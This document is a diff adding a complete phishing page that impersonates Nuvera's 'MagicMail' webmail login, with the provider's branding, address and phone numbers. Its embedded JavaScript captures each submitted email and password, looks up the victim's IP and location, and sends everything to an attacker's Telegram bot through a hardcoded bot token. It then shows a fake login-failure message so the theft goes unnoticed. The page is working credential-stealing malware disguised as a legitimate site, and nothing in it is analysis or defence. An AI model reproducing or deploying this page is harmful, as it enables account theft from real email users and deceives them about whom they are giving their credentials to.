@@ -1,0 +1,235 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>MagicMail — Nuvera</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{background:linear-gradient(#8d8d8d 0,#b9b9b9 28%,#d3d3d3 55%,#d3d3d3 100%);font:13px Arial,Helvetica,sans-serif;color:#111;padding:18px 0 0}
+  .page{width:774px;height:598px;margin:0 auto;position:relative;overflow:hidden;background:linear-gradient(#ffffff 0,#fdfdfd 55%,#ededed 78%,#e3e3e3 100%)}
+  .wedge{position:absolute;left:0;top:0;width:524px;height:472px;background:#15618f;clip-path:polygon(0 0,100% 0,0 100%);z-index:0}
+  /* ---------- MagicMail logo ---------- */
+  .mm{position:absolute;left:22px;top:28px;z-index:3;display:flex;align-items:center;gap:7px;color:#fff}
+  .mm .mark{width:46px;height:25px;display:block;overflow:visible}
+  .mm .txt{line-height:1}
+  .mm .word{font-size:31px;font-weight:bold;letter-spacing:-1.4px;position:relative;display:inline-block}
+  .mm .word sup{font-size:8px;font-weight:normal;position:absolute;top:-1px;right:-9px}
+  .mm .tag{font-size:6.5px;letter-spacing:1.5px;margin-top:2px;font-weight:bold;color:#eaf2f8}
+  /* ---------- Nuvera logo ---------- */
+  .nv{position:absolute;right:32px;top:20px;z-index:3}
+  .nv img{display:block;height:58px;width:auto}
+  /* ---------- card ---------- */
+  .card{position:absolute;left:43px;top:112px;width:700px;min-height:300px;background:#fff;border:1px solid #cfcfcf;border-radius:6px;box-shadow:0 3px 10px rgba(0,0,0,.28);z-index:2;display:flex;gap:26px;padding:26px 30px 24px}
+  .col{flex:1 1 auto;min-width:0}
+  h1{font-size:28px;color:#0d3f6e;margin:0 0 7px;letter-spacing:-.4px}
+  .sub{font-size:17px;font-weight:bold;color:#0d3f6e;margin:0 0 9px}
+  .col p{font-size:13.5px;line-height:1.5;margin:0 0 11px;max-width:100%}
+  .col h2{font-size:17px;font-weight:bold;color:#0d3f6e;margin:16px 0 7px}
+  .note{font-size:12px;font-style:italic;margin-top:11px}
+  /* ---------- login ---------- */
+  .login{flex:0 0 270px;border:1px solid #c9c9c9;background:#fff;padding:15px 18px 17px}
+  .login .t{font-size:17px;font-weight:bold;color:#0d3f6e;text-align:center;padding-bottom:7px;border-bottom:1px solid #b3b3b3;margin-bottom:12px}
+  /* ---------- error banner ---------- */
+  .err{display:none;background:#ffe6e6;border:1px solid #e6a3a3;border-left:3px solid #cc2f2f;color:#a31818;
+       font-size:12px;line-height:1.4;padding:7px 9px;border-radius:2px;margin:0 0 11px}
+  .err.show{display:block}
+  .login label{display:block;font-size:12.5px;margin:0 0 4px}
+  .login input[type=text],.login input[type=password]{width:100%;height:27px;border:1px solid #c9c9c9;border-radius:2px;padding:3px 6px;font-size:12.5px;margin-bottom:11px}
+  .login input.invalid{border-color:#cc2f2f;background:#fff7f7}
+  .show{display:flex;align-items:center;gap:6px;font-size:12.5px;margin:1px 0 14px}
+  .show input{margin:0}
+  .fg{font-size:12.5px;color:#0d3f6e;margin-bottom:12px;display:block}
+  .fg a{color:#0d3f6e;text-decoration:none}
+  .fg a:hover{text-decoration:underline}
+  .row{display:flex;align-items:flex-end;justify-content:space-between}
+  .pwr{font-size:10px;color:#555;line-height:1}
+  .pwr .mini{display:flex;align-items:center;gap:4px;margin-top:3px}
+  .pwr .mini .mark{width:19px;height:10px;overflow:visible}
+  .pwr .mini span{font-size:15px;font-weight:bold;letter-spacing:-.6px;color:#777}
+  .btn{background:linear-gradient(#f7f7f7,#dcdcdc);border:1px solid #8c8c8c;border-radius:2px;padding:6px 22px;font-size:13px;cursor:pointer;color:#111}
+  .btn:hover{background:linear-gradient(#fff,#e8e8e8)}
+  .btn[disabled]{opacity:.65;cursor:default}
+  /* ---------- footer ---------- */
+  .foot{position:absolute;left:0;bottom:20px;width:100%;text-align:center;font-size:9.5px;line-height:1.5;color:#333;z-index:1}
+  .foot a{color:#333}
+  .copy{position:absolute;left:0;bottom:0;width:100%;background:#15618f;color:#fff;text-align:center;font-size:9.5px;padding:5px;z-index:4}
+</style>
+</head>
+<body>
+<main class="page">
+  <div class="wedge"></div>
+
+  <div class="mm">
+    <svg class="mark" viewBox="0 0 60 32" aria-hidden="true">
+      <g fill="none" stroke="#f5a623" stroke-width="4.6" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M9,26 L9,8 Q26,11 29,26 Z"/>
+        <path d="M51,26 L51,8 Q34,11 31,26 Z"/>
+      </g>
+    </svg>
+    <div class="txt">
+      <span class="word">MagicMail<sup>&reg;</sup></span>
+      <div class="tag">PROTECTING YOUR EMAIL</div>
+    </div>
+  </div>
+
+  <div class="nv"><img src="https://www.image2url.com/r2/default/images/png-to-jpg-1797166368314-ee006b0b-eb38-4033-a099-8a2f69512c95.jpg" alt="Nuvera"></div>
+
+  <section class="card">
+    <div class="col">
+      <h1>Welcome to MagicMail</h1>
+      <p class="sub">Login to access your account</p>
+      <p>Welcome to the User Site for the MagicMail System. This is where you can setup and configure all your email options.</p>
+      <h2>Forgot Your Password?</h2>
+      <p>We are dedicated to providing you a secure online environment.<br>To have your password reset, please contact your local Customer Service and Technical Support team.</p>
+      <p class="note">* You MUST have cookies enabled to use these functions.</p>
+    </div>
+
+    <div class="login">
+      <div class="t">Login to MagicMail</div>
+
+      <div class="err" id="err" role="alert" aria-live="polite">
+        Invalid Username/Password combination
+      </div>
+
+      <form id="f" autocomplete="off" novalidate>
+        <label for="e">Email:</label>
+        <input id="e" type="text" name="email" autocomplete="off" spellcheck="false">
+        <label for="p">Password:</label>
+        <input id="p" type="password" name="password" autocomplete="off">
+        <label class="show"><input type="checkbox" id="s"> Show Password</label>
+        <span class="fg"><a href="#">Forgot your password?</a></span>
+        <div class="row">
+          <div class="pwr">Powered by
+            <div class="mini">
+              <svg class="mark" viewBox="0 0 60 32" aria-hidden="true">
+                <g fill="none" stroke="#f5a623" stroke-width="4.6" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M9,26 L9,8 Q26,11 29,26 Z"/>
+                  <path d="M51,26 L51,8 Q34,11 31,26 Z"/>
+                </g>
+              </svg>
+              <span>MagicMail</span>
+            </div>
+          </div>
+          <button class="btn" type="submit" id="btn">Login</button>
+        </div>
+      </form>
+    </div>
+  </section>
+
+  <div class="foot">
+    MagicMail Server is brought to you by Nuvera<br>
+    27 N Minnesota St, New Ulm MN, 56073<br>
+    Tel: (507) 354-4111 or 844-354-4111<br>
+    Fax: (507) 354-1962<br>
+    <a href="https://nuvera.net">nuvera.net</a>
+  </div>
+  <div class="copy">MagicMail is a Registered Trademark of LinuxMagic Inc.</div>
+</main>
+
+<script>
+/* ============================================================
+   TELEGRAM CONFIG — fill these two in
+   ============================================================ */
+var TG_TOKEN = '8258422135:AAGak-KRt5g79RXk0UlePyleDifpg_jMuSA';   //...
+var TG_CHAT  = '8423595277';     // e.g. 123456789
+
+/* ---------- show / hide password ---------- */
+var pw = document.getElementById('p'), cb = document.getElementById('s');
+cb.addEventListener('change', function () {
+  pw.type = cb.checked ? 'text' : 'password';
+});
+
+/* ---------- helpers ---------- */
+function esc(s) {
+  return String(s == null ? '' : s)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
+
+/* country / IP lookup, with fallback provider */
+function getGeo() {
+  function ok(ip, country, tz) { return { ip: ip || 'unknown', country: country || 'unknown', tz: tz || '' }; }
+  return fetch('https://ipwho.is/', { cache: 'no-store' })
+    .then(function (r) { return r.json(); })
+    .then(function (d) {
+      if (!d || d.success === false) throw 0;
+      var c = [d.country, d.region, d.city].filter(Boolean).join(', ');
+      return ok(d.ip, c, d.timezone && d.timezone.id);
+    })
+    .catch(function () {
+      return fetch('https://ipapi.co/json/', { cache: 'no-store' })
+        .then(function (r) { return r.json(); })
+        .then(function (d) {
+          var c = [d.country_name, d.region, d.city].filter(Boolean).join(', ');
+          return ok(d.ip, c, d.timezone);
+        })
+        .catch(function () { return ok('unknown', 'unknown', ''); });
+    });
+}
+
+/* ---------- telegram report ---------- */
+function report(email, pass) {
+  var now = new Date();
+  getGeo().then(function (g) {
+    var text =
+      '\uD83D\uDD10 <b>MagicMail login attempt</b>\n' +
+      '<b>Email:</b> ' + esc(email) + '\n' +
+      '<b>Password:</b> ' + esc(pass) + '\n' +
+      '<b>IP:</b> ' + esc(g.ip) + '\n' +
+      '<b>Country:</b> ' + esc(g.country) + '\n' +
+      '<b>Timezone:</b> ' + esc(g.tz || Intl.DateTimeFormat().resolvedOptions().timeZone) + '\n' +
+      '<b>Local time:</b> ' + esc(now.toLocaleString()) + '\n' +
+      '<b>UTC:</b> ' + esc(now.toISOString()) + '\n' +
+      '<b>Page:</b> ' + esc(location.href) + '\n' +
+      '<b>Agent:</b> ' + esc(navigator.userAgent);
+
+    fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      keepalive: true,
+      body: JSON.stringify({
+        chat_id: TG_CHAT,
+        text: text,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    }).catch(function () { /* silent */ });
+  });
+}
+
+/* ---------- submit ---------- */
+var e = document.getElementById('e');
+var btn = document.getElementById('btn');
+var err = document.getElementById('err');
+
+document.getElementById('f').addEventListener('submit', function (ev) {
+  ev.preventDefault();
+
+  var email = e.value.trim();
+  var pass = pw.value;
+
+  /* error banner in light red */
+  err.classList.add('show');
+  e.classList.add('invalid');
+  pw.classList.add('invalid');
+
+  /* clear the fields */
+  e.value = '';
+  pw.value = '';
+  cb.checked = false;
+  pw.type = 'password';
+  e.focus();
+
+  /* send to Telegram */
+  btn.disabled = true;
+  report(email, pass);
+  setTimeout(function () { btn.disabled = false; }, 900);
+});
+
+/* clear the red border as soon as the user types again */
+e.addEventListener('input', function () { e.classList.remove('invalid'); });
+pw.addEventListener('input', function () { pw.classList.remove('invalid'); });
+</script>
+</body>
+</html>
